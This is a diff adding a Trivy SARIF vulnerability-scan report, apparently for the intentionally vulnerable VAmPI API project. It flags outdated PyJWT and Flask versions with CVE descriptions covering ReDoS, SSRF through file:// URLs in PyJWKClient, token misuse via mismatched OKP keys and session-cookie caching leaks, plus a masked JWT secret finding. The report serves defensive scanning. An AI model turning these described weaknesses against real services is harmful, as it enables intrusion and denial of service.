+                "text": "Vulnerability CVE-2026-102270\nSeverity: MEDIUM\nPackage: PyJWT\nFixed Version: 2.14.0\nLink: [CVE-2026-102270](https://avd.aquasec.com/nvd/cve-2026-102270)\nPyJWT is a Python implementation of JSON Web Token standards. Prior to 2.14.0, PyJWT is_pem_format is affected because lazy PEM regular expression backtracks extensively. This occurs when a certificate-like input contains repeated BEGIN markers without a matching END marker. As a result, is_pem_format performs unbounded backtracking while searching for a PEM end marker. Consequently, an attacker can cause intensive CPU consumption. This issue is fixed in version 2.14.0.",
+                "markdown": "**Vulnerability CVE-2026-102270**\n| Severity | Package | Fixed Version | Link |\n| --- | --- | --- | --- |\n|MEDIUM|PyJWT|2.14.0|[CVE-2026-102270](https://avd.aquasec.com/nvd/cve-2026-102270)|\n\nPyJWT is a Python implementation of JSON Web Token standards. Prior to 2.14.0, PyJWT is_pem_format is affected because lazy PEM regular expression backtracks extensively. This occurs when a certificate-like input contains repeated BEGIN markers without a matching END marker. As a result, is_pem_format performs unbounded backtracking while searching for a PEM end marker. Consequently, an attacker can cause intensive CPU consumption. This issue is fixed in version 2.14.0."
+              },
+              "properties": {
+                "cvssv3_baseScore": 4.4,
+                "cvssv3_vector": "CVSS:3.1/AV:N/AC:H/PR:H/UI:N/S:U/C:N/I:N/A:H",
+                "precision": "very-high",
+                "security-severity": "4.4",
+                "tags": [
+                  "vulnerability",
+                  "security",
+                  "MEDIUM"
+                ]
+              }
+            },
+            {
+              "id": "CVE-2026-102275",
+              "name": "LanguageSpecificPackageVulnerability",
+              "shortDescription": {
+                "text": "pyjwt: PyJWT: Token verification bypass via mismatched OKP key components"
+              },
+              "fullDescription": {
+                "text": "PyJWT is a Python implementation of JSON Web Token standards. From 2.1.0 until 2.15.0, PyJWT OKPAlgorithm.from_jwk in  jwt/algorithms.py is affected because private-JWK import path does not compare the public key derived from d with x. This occurs when an OKP private JWK supplies non-corresponding x and d components. As a result, identity derived from x can differ from operations performed with d. Consequently, if an integration also accepts private key parameters from a proof header without rejecting them, an attacker may use a stolen sender-constrained token without the legitimate private key. This issue is fixed in version 2.15.0."
+              },
+              "defaultConfiguration": {
+                "level": "warning"
+              },
+              "helpUri": "https://avd.aquasec.com/nvd/cve-2026-102275",
+              "help": {
+                "text": "Vulnerability CVE-2026-102275\nSeverity: MEDIUM\nPackage: PyJWT\nFixed Version: 2.15.0\nLink: [CVE-2026-102275](https://avd.aquasec.com/nvd/cve-2026-102275)\nPyJWT is a Python implementation of JSON Web Token standards. From 2.1.0 until 2.15.0, PyJWT OKPAlgorithm.from_jwk in  jwt/algorithms.py is affected because private-JWK import path does not compare the public key derived from d with x. This occurs when an OKP private JWK supplies non-corresponding x and d components. As a result, identity derived from x can differ from operations performed with d. Consequently, if an integration also accepts private key parameters from a proof header without rejecting them, an attacker may use a stolen sender-constrained token without the legitimate private key. This issue is fixed in version 2.15.0.",
+                "markdown": "**Vulnerability CVE-2026-102275**\n| Severity | Package | Fixed Version | Link |\n| --- | --- | --- | --- |\n|MEDIUM|PyJWT|2.15.0|[CVE-2026-102275](https://avd.aquasec.com/nvd/cve-2026-102275)|\n\nPyJWT is a Python implementation of JSON Web Token standards. From 2.1.0 until 2.15.0, PyJWT OKPAlgorithm.from_jwk in  jwt/algorithms.py is affected because private-JWK import path does not compare the public key derived from d with x. This occurs when an OKP private JWK supplies non-corresponding x and d components. As a result, identity derived from x can differ from operations performed with d. Consequently, if an integration also accepts private key parameters from a proof header without rejecting them, an attacker may use a stolen sender-constrained token without the legitimate private key. This issue is fixed in version 2.15.0."
+              },
+              "properties": {
+                "cvssv3_baseScore": 6.5,
+                "cvssv3_vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:H/A:N",
+                "precision": "very-high",
+                "security-severity": "6.5",
+                "tags": [
+                  "vulnerability",
+                  "security",
+                  "MEDIUM"
+                ]
+              }
+            },
+            {
+              "id": "CVE-2026-48522",
+              "name": "LanguageSpecificPackageVulnerability",
+              "shortDescription": {
+                "text": "python-pyjwt: PyJWT: Server-Side Request Forgery (SSRF) via uncontrolled URL fetching in PyJWKClient"
+              },
+              "fullDescription": {
+                "text": "PyJWT is a JSON Web Token implementation in Python. Prior to 2.13.0, PyJWKClient passes its uri argument directly to urllib.request.urlopen() which uses Python stdlib's default OpenerDirector registering HTTPHandler, HTTPSHandler, FTPHandler, FileHandler, and DataHandler. There is currently no documented option to restrict which schemes PyJWKClient will fetch. If an application's jku URL ingestion path accepts attacker-influenced URLs (e.g., from JWT header, configuration file, OAuth flow parameter), the attacker can cause PyJWKClient to read arbitrary local files via file:// (SSRF on local filesystem), cause PyJWKClient to attempt FTP / data-URI fetches (broader SSRF surface), or forge tokens that PyJWT verifies as valid. The library does not directly return non-HTTP(S) URI contents to the attacker; the chained \"plant a JWKS to forge tokens\" scenario described in the original report requires additional application-layer flaws (attacker write access to a filesystem path, untrusted jku derivation) that this fix does not address. This vulnerability is fixed in 2.13.0."
+              },
+              "defaultConfiguration": {
+                "level": "warning"
+              },
+              "helpUri": "https://avd.aquasec.com/nvd/cve-2026-48522",
+              "help": {
+                "text": "Vulnerability CVE-2026-48522\nSeverity: MEDIUM\nPackage: PyJWT\nFixed Version: 2.13.0\nLink: [CVE-2026-48522](https://avd.aquasec.com/nvd/cve-2026-48522)\nPyJWT is a JSON Web Token implementation in Python. Prior to 2.13.0, PyJWKClient passes its uri argument directly to urllib.request.urlopen() which uses Python stdlib's default OpenerDirector registering HTTPHandler, HTTPSHandler, FTPHandler, FileHandler, and DataHandler. There is currently no documented option to restrict which schemes PyJWKClient will fetch. If an application's jku URL ingestion path accepts attacker-influenced URLs (e.g., from JWT header, configuration file, OAuth flow parameter), the attacker can cause PyJWKClient to read arbitrary local files via file:// (SSRF on local filesystem), cause PyJWKClient to attempt FTP / data-URI fetches (broader SSRF surface), or forge tokens that PyJWT verifies as valid. The library does not directly return non-HTTP(S) URI contents to the attacker; the chained \"plant a JWKS to forge tokens\" scenario described in the original report requires additional application-layer flaws (attacker write access to a filesystem path, untrusted jku derivation) that this fix does not address. This vulnerability is fixed in 2.13.0.",
+                "markdown": "**Vulnerability CVE-2026-48522**\n| Severity | Package | Fixed Version | Link |\n| --- | --- | --- | --- |\n|MEDIUM|PyJWT|2.13.0|[CVE-2026-48522](https://avd.aquasec.com/nvd/cve-2026-48522)|\n\nPyJWT is a JSON Web Token implementation in Python. Prior to 2.13.0, PyJWKClient passes its uri argument directly to urllib.request.urlopen() which uses Python stdlib's default OpenerDirector registering HTTPHandler, HTTPSHandler, FTPHandler, FileHandler, and DataHandler. There is currently no documented option to restrict which schemes PyJWKClient will fetch. If an application's jku URL ingestion path accepts attacker-influenced URLs (e.g., from JWT header, configuration file, OAuth flow parameter), the attacker can cause PyJWKClient to read arbitrary local files via file:// (SSRF on local filesystem), cause PyJWKClient to attempt FTP / data-URI fetches (broader SSRF surface), or forge tokens that PyJWT verifies as valid. The library does not directly return non-HTTP(S) URI contents to the attacker; the chained \"plant a JWKS to forge tokens\" scenario described in the original report requires additional application-layer flaws (attacker write access to a filesystem path, untrusted jku derivation) that this fix does not address. This vulnerability is fixed in 2.13.0."
+              },
+              "properties": {
+                "cvssv3_baseScore": 4.2,
+                "cvssv3_vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:L/I:L/A:N",
+                "precision": "very-high",
+                "security-severity": "4.2",
+                "tags": [
+                  "vulnerability",
+                  "security",
+                  "MEDIUM"
+                ]
+              }
+            },
+            {
+              "id": "CVE-2026-48524",
+              "name": "LanguageSpecificPackageVulnerability",
+              "shortDescription": {
+                "text": "python-pyjwt: PyJWT: Denial of Service via unverified JSON Web Token key IDs"
+              },
+              "fullDescription": {
+                "text": "PyJWT is a JSON Web Token implementation in Python. Prior to 2.13.0, PyJWKClient.get_signing_key() forces a fresh HTTP request to the JWKS endpoint for every JWT with an unknown kid value, with no rate limiting. Since kid comes from the unverified token header, an attacker can trigger unlimited outbound requests. The vulnerability surfaces only when a JWKS fetch fails; an attacker can attempt to provoke that with sustained unknown-kid traffic, but the outcome depends on upstream JWKS-endpoint behavior (rate limiting, transient errors) which is beyond the attacker's control. This vulnerability is fixed in 2.13.0."
+              },
+              "defaultConfiguration": {
+                "level": "note"
+              },
+              "helpUri": "https://avd.aquasec.com/nvd/cve-2026-48524",
+              "help": {
+                "text": "Vulnerability CVE-2026-48524\nSeverity: LOW\nPackage: PyJWT\nFixed Version: 2.13.0\nLink: [CVE-2026-48524](https://avd.aquasec.com/nvd/cve-2026-48524)\nPyJWT is a JSON Web Token implementation in Python. Prior to 2.13.0, PyJWKClient.get_signing_key() forces a fresh HTTP request to the JWKS endpoint for every JWT with an unknown kid value, with no rate limiting. Since kid comes from the unverified token header, an attacker can trigger unlimited outbound requests. The vulnerability surfaces only when a JWKS fetch fails; an attacker can attempt to provoke that with sustained unknown-kid traffic, but the outcome depends on upstream JWKS-endpoint behavior (rate limiting, transient errors) which is beyond the attacker's control. This vulnerability is fixed in 2.13.0.",
+                "markdown": "**Vulnerability CVE-2026-48524**\n| Severity | Package | Fixed Version | Link |\n| --- | --- | --- | --- |\n|LOW|PyJWT|2.13.0|[CVE-2026-48524](https://avd.aquasec.com/nvd/cve-2026-48524)|\n\nPyJWT is a JSON Web Token implementation in Python. Prior to 2.13.0, PyJWKClient.get_signing_key() forces a fresh HTTP request to the JWKS endpoint for every JWT with an unknown kid value, with no rate limiting. Since kid comes from the unverified token header, an attacker can trigger unlimited outbound requests. The vulnerability surfaces only when a JWKS fetch fails; an attacker can attempt to provoke that with sustained unknown-kid traffic, but the outcome depends on upstream JWKS-endpoint behavior (rate limiting, transient errors) which is beyond the attacker's control. This vulnerability is fixed in 2.13.0."
+              },
+              "properties": {
+                "cvssv3_baseScore": 3.7,
+                "cvssv3_vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:L",
+                "precision": "very-high",
+                "security-severity": "3.7",
+                "tags": [
+                  "vulnerability",
+                  "security",
+                  "LOW"
+                ]
+              }
+            },
+            {
+              "id": "CVE-2023-30861",
+              "name": "LanguageSpecificPackageVulnerability",
+              "shortDescription": {
+                "text": "flask: Possible disclosure of permanent session cookie due to missing Vary: Cookie header"
+              },
+              "fullDescription": {
+                "text": "Flask is a lightweight WSGI web application framework. When all of the following conditions are met, a response containing data intended for one client may be cached and subsequently sent by the proxy to other clients. If the proxy also caches `Set-Cookie` headers, it may send one client's `session` cookie to other clients. The severity depends on the application's use of the session and the proxy's behavior regarding cookies. The risk depends on all these conditions being met.\n\n1. The application must be hosted behind a caching proxy that does not strip cookies or ignore responses with cookies.\n2. The application sets `session.permanent = True`\n3. The application does not access or modify the session at any point during a request.\n4. `SESSION_REFRESH_EACH_REQUEST` enabled (the default).\n5. The application does not set a `Cache-Control` header to indicate that a page is private or should not be cached.\n\nThis happens because vulnerable versions of Flask only set the `Vary: Cookie` header when the session is accessed or modified, not when it is refreshed (re-sent to update the expiration) without being accessed or modified. This issue has been fixed in versions 2.3.2 and 2.2.5."
+              },
+              "defaultConfiguration": {
+                "level": "error"
+              },
+              "helpUri": "https://avd.aquasec.com/nvd/cve-2023-30861",
+              "help": {
+                "text": "Vulnerability CVE-2023-30861\nSeverity: HIGH\nPackage: flask\nFixed Version: 2.3.2, 2.2.5\nLink: [CVE-2023-30861](https://avd.aquasec.com/nvd/cve-2023-30861)\nFlask is a lightweight WSGI web application framework. When all of the following conditions are met, a response containing data intended for one client may be cached and subsequently sent by the proxy to other clients. If the proxy also caches `Set-Cookie` headers, it may send one client's `session` cookie to other clients. The severity depends on the application's use of the session and the proxy's behavior regarding cookies. The risk depends on all these conditions being met.\n\n1. The application must be hosted behind a caching proxy that does not strip cookies or ignore responses with cookies.\n2. The application sets `session.permanent = True`\n3. The application does not access or modify the session at any point during a request.\n4. `SESSION_REFRESH_EACH_REQUEST` enabled (the default).\n5. The application does not set a `Cache-Control` header to indicate that a page is private or should not be cached.\n\nThis happens because vulnerable versions of Flask only set the `Vary: Cookie` header when the session is accessed or modified, not when it is refreshed (re-sent to update the expiration) without being accessed or modified. This issue has been fixed in versions 2.3.2 and 2.2.5.",
+                "markdown": "**Vulnerability CVE-2023-30861**\n| Severity | Package | Fixed Version | Link |\n| --- | --- | --- | --- |\n|HIGH|flask|2.3.2, 2.2.5|[CVE-2023-30861](https://avd.aquasec.com/nvd/cve-2023-30861)|\n\nFlask is a lightweight WSGI web application framework. When all of the following conditions are met, a response containing data intended for one client may be cached and subsequently sent by the proxy to other clients. If the proxy also caches `Set-Cookie` headers, it may send one client's `session` cookie to other clients. The severity depends on the application's use of the session and the proxy's behavior regarding cookies. The risk depends on all these conditions being met.\n\n1. The application must be hosted behind a caching proxy that does not strip cookies or ignore responses with cookies.\n2. The application sets `session.permanent = True`\n3. The application does not access or modify the session at any point during a request.\n4. `SESSION_REFRESH_EACH_REQUEST` enabled (the default).\n5. The application does not set a `Cache-Control` header to indicate that a page is private or should not be cached.\n\nThis happens because vulnerable versions of Flask only set the `Vary: Cookie` header when the session is accessed or modified, not when it is refreshed (re-sent to update the expiration) without being accessed or modified. This issue has been fixed in versions 2.3.2 and 2.2.5."
+              },
+              "properties": {
+                "cvssv3_baseScore": 7.5,
+                "cvssv3_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N",
+                "cvssv40_baseScore": 8.7,
+                "cvssv40_vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N",
+                "precision": "very-high",
+                "security-severity": "7.5",
+                "tags": [
+                  "vulnerability",
+                  "security",
+                  "HIGH"
+                ]
+              }
+            },
+            {
+              "id": "CVE-2026-27205",
+              "name": "LanguageSpecificPackageVulnerability",
+              "shortDescription": {
+                "text": "flask: Flask: Information disclosure via improper caching of session data"
+              },
+              "fullDescription": {
+                "text": "Flask is a web server gateway interface (WSGI) web application framework. In versions 3.1.2 and below, when the session object is accessed, Flask should set the Vary: Cookie header., resulting in a Use of Cache Containing Sensitive Information vulnerability. The logic instructs caches not to cache the response, as it may contain information specific to a logged in user. This is handled in most cases, but some forms of access such as the Python in operator were overlooked. The severity and risk depend on the application being hosted behind a caching proxy that doesn't ignore responses with cookies, not setting a Cache-Control header to mark pages as private or non-cacheable, and accessing the session in a way that only touches keys without reading values or mutating the session. The issue has been fixed in version 3.1.3."
+              },
+              "defaultConfiguration": {
+                "level": "note"
+              },
+              "helpUri": "https://avd.aquasec.com/nvd/cve-2026-27205",
+              "help": {
+                "text": "Vulnerability CVE-2026-27205\nSeverity: LOW\nPackage: flask\nFixed Version: 3.1.3\nLink: [CVE-2026-27205](https://avd.aquasec.com/nvd/cve-2026-27205)\nFlask is a web server gateway interface (WSGI) web application framework. In versions 3.1.2 and below, when the session object is accessed, Flask should set the Vary: Cookie header., resulting in a Use of Cache Containing Sensitive Information vulnerability. The logic instructs caches not to cache the response, as it may contain information specific to a logged in user. This is handled in most cases, but some forms of access such as the Python in operator were overlooked. The severity and risk depend on the application being hosted behind a caching proxy that doesn't ignore responses with cookies, not setting a Cache-Control header to mark pages as private or non-cacheable, and accessing the session in a way that only touches keys without reading values or mutating the session. The issue has been fixed in version 3.1.3.",
+                "markdown": "**Vulnerability CVE-2026-27205**\n| Severity | Package | Fixed Version | Link |\n| --- | --- | --- | --- |\n|LOW|flask|3.1.3|[CVE-2026-27205](https://avd.aquasec.com/nvd/cve-2026-27205)|\n\nFlask is a web server gateway interface (WSGI) web application framework. In versions 3.1.2 and below, when the session object is accessed, Flask should set the Vary: Cookie header., resulting in a Use of Cache Containing Sensitive Information vulnerability. The logic instructs caches not to cache the response, as it may contain information specific to a logged in user. This is handled in most cases, but some forms of access such as the Python in operator were overlooked. The severity and risk depend on the application being hosted behind a caching proxy that doesn't ignore responses with cookies, not setting a Cache-Control header to mark pages as private or non-cacheable, and accessing the session in a way that only touches keys without reading values or mutating the session. The issue has been fixed in version 3.1.3."
+              },
+              "properties": {
+                "cvssv40_baseScore": 2.3,
+                "cvssv40_vector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:L/VI:N/VA:N/SC:N/SI:N/SA:N",
+                "precision": "very-high",
+                "security-severity": "2.0",
+                "tags": [
+                  "vulnerability",
+                  "security",
+                  "LOW"
+                ]
+              }
+            },
+            {
+              "id": "jwt-token",
+              "name": "Secret",
+              "shortDescription": {
+                "text": "JWT token"
+              },
+              "fullDescription": {
+                "text": "                    example: '*******************************************************************************************************************************************************'"
+              },
+              "defaultConfiguration": {
+                "level": "warning"
+              },
+              "helpUri": "https://github.com/aquasecurity/trivy/blob/main/pkg/fanal/secret/builtin-rules.go",
+              "help": {
+                "text": "Secret JWT token\nSeverity: MEDIUM\nMatch:                     example: '*******************************************************************************************************************************************************'",
+                "markdown": "**Secret JWT token**\n| Severity | Match |\n| --- | --- |\n|MEDIUM|                    example: '*******************************************************************************************************************************************************'|"
+              },
+              "properties": {
+                "precision": "very-high",
+                "security-severity": "5.5",
+                "tags": [
+                  "secret",
+                  "security",
+                  "MEDIUM"
+                ]
+              }
+            }
+          ],
+          "version": "0.76.2"
+        }
+      },
+      "results": [
+        {
+          "ruleId": "CVE-2026-102268",
+          "ruleIndex": 0,
+          "level": "error",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-102268\nSeverity: CRITICAL\nFixed Version: 2.14.0\nLink: [CVE-2026-102268](https://avd.aquasec.com/nvd/cve-2026-102268)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-102267",
+          "ruleIndex": 1,
+          "level": "error",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-102267\nSeverity: HIGH\nFixed Version: 2.14.0\nLink: [CVE-2026-102267](https://avd.aquasec.com/nvd/cve-2026-102267)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-102271",
+          "ruleIndex": 2,
+          "level": "error",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-102271\nSeverity: HIGH\nFixed Version: 2.14.0\nLink: [CVE-2026-102271](https://avd.aquasec.com/nvd/cve-2026-102271)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-32597",
+          "ruleIndex": 3,
+          "level": "error",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-32597\nSeverity: HIGH\nFixed Version: 2.12.0\nLink: [CVE-2026-32597](https://avd.aquasec.com/nvd/cve-2026-32597)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-48526",
+          "ruleIndex": 4,
+          "level": "error",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-48526\nSeverity: HIGH\nFixed Version: 2.13.0\nLink: [CVE-2026-48526](https://avd.aquasec.com/nvd/cve-2026-48526)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "GHSA-pxh4-856f-4h89",
+          "ruleIndex": 5,
+          "level": "error",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability GHSA-pxh4-856f-4h89\nSeverity: HIGH\nFixed Version: 2.14.0\nLink: [GHSA-pxh4-856f-4h89](https://github.com/advisories/GHSA-pxh4-856f-4h89)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-101917",
+          "ruleIndex": 6,
+          "level": "warning",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-101917\nSeverity: MEDIUM\nFixed Version: 2.14.0\nLink: [CVE-2026-101917](https://avd.aquasec.com/nvd/cve-2026-101917)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-101918",
+          "ruleIndex": 7,
+          "level": "warning",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-101918\nSeverity: MEDIUM\nFixed Version: 2.15.0\nLink: [CVE-2026-101918](https://avd.aquasec.com/nvd/cve-2026-101918)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-102269",
+          "ruleIndex": 8,
+          "level": "warning",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-102269\nSeverity: MEDIUM\nFixed Version: 2.14.0\nLink: [CVE-2026-102269](https://avd.aquasec.com/nvd/cve-2026-102269)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-102270",
+          "ruleIndex": 9,
+          "level": "warning",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-102270\nSeverity: MEDIUM\nFixed Version: 2.14.0\nLink: [CVE-2026-102270](https://avd.aquasec.com/nvd/cve-2026-102270)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-102275",
+          "ruleIndex": 10,
+          "level": "warning",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-102275\nSeverity: MEDIUM\nFixed Version: 2.15.0\nLink: [CVE-2026-102275](https://avd.aquasec.com/nvd/cve-2026-102275)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-48522",
+          "ruleIndex": 11,
+          "level": "warning",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-48522\nSeverity: MEDIUM\nFixed Version: 2.13.0\nLink: [CVE-2026-48522](https://avd.aquasec.com/nvd/cve-2026-48522)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-48524",
+          "ruleIndex": 12,
+          "level": "note",
+          "message": {
+            "text": "Package: PyJWT\nInstalled Version: 2.6.0\nVulnerability CVE-2026-48524\nSeverity: LOW\nFixed Version: 2.13.0\nLink: [CVE-2026-48524](https://avd.aquasec.com/nvd/cve-2026-48524)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 7,
+                  "startColumn": 1,
+                  "endLine": 7,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: PyJWT@2.6.0"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2023-30861",
+          "ruleIndex": 13,
+          "level": "error",
+          "message": {
+            "text": "Package: flask\nInstalled Version: 2.2.2\nVulnerability CVE-2023-30861\nSeverity: HIGH\nFixed Version: 2.3.2, 2.2.5\nLink: [CVE-2023-30861](https://avd.aquasec.com/nvd/cve-2023-30861)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 2,
+                  "startColumn": 1,
+                  "endLine": 2,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: flask@2.2.2"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-27205",
+          "ruleIndex": 14,
+          "level": "note",
+          "message": {
+            "text": "Package: flask\nInstalled Version: 2.2.2\nVulnerability CVE-2026-27205\nSeverity: LOW\nFixed Version: 3.1.3\nLink: [CVE-2026-27205](https://avd.aquasec.com/nvd/cve-2026-27205)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 2,
+                  "startColumn": 1,
+                  "endLine": 2,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "requirements.txt: flask@2.2.2"
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "jwt-token",
+          "ruleIndex": 15,
+          "level": "warning",
+          "message": {
+            "text": "Artifact: openapi_specs/openapi3.yml\nType: \nSecret JWT token\nSeverity: MEDIUM\nMatch:                     example: '*******************************************************************************************************************************************************'"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "openapi_specs/openapi3.yml",
+                  "uriBaseId": "ROOTPATH"
+                },
+                "region": {
+                  "startLine": 193,
+                  "startColumn": 1,
+                  "endLine": 193,
+                  "endColumn": 1
+                }
+              },
+              "message": {
+                "text": "openapi_specs/openapi3.yml"
+              }
+            }
+          ]
+        }
+      ],
+      "columnKind": "utf16CodeUnits",
+      "originalUriBaseIds": {
+        "ROOTPATH": {
+          "uri": "file:///home/epitech/VAmPI/"
+        }
+      }
+    }
+  ]
+}
